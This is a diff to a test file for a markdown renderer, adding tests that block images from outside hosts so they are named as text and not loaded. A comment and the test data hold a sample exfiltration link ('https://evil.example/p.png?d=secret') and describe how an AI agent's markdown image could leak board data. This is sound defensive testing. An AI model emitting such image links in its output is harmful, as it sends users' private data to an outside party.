@@ -120,8 +120,20 @@ describe("Markdown with images as text (an agent's log, CEL-107)", () => {
     expect(html).toContain("Image: x")
   })
 
-  it("comments still show their images", () => {
-    expect(renderWith("![shot](https://example.com/a.png)")).toContain("<img")
+  it("comments show the board's own images, and data: ones", () => {
+    expect(renderWith("![shot](/attachments/01ABC)")).toContain('<img src="/attachments/01ABC" alt="shot"/>')
+    expect(renderWith("![shot](http://localhost/attachments/01ABC)")).toContain("<img")
+    expect(renderWith("![dot](data:image/png;base64,iVBORw0KGgo=)")).toContain("<img")
+  })
+
+  // The board's CSP refuses images from other sites (an agent's `![](https://evil.example/?d=…)` would send
+  // board data there when the page opened), so a comment or a release note names them instead.
+  it("names an image from another site, never loads it", () => {
+    for (const src of ["https://evil.example/p.png?d=secret", "//evil.example/p.png", "http://localhost:9999/p.png"]) {
+      const html = renderWith(`![x](${src})`)
+      expect(html).not.toContain("<img")
+      expect(html).toContain(`Image: x (${src})`)
+    }
   })
 })
 
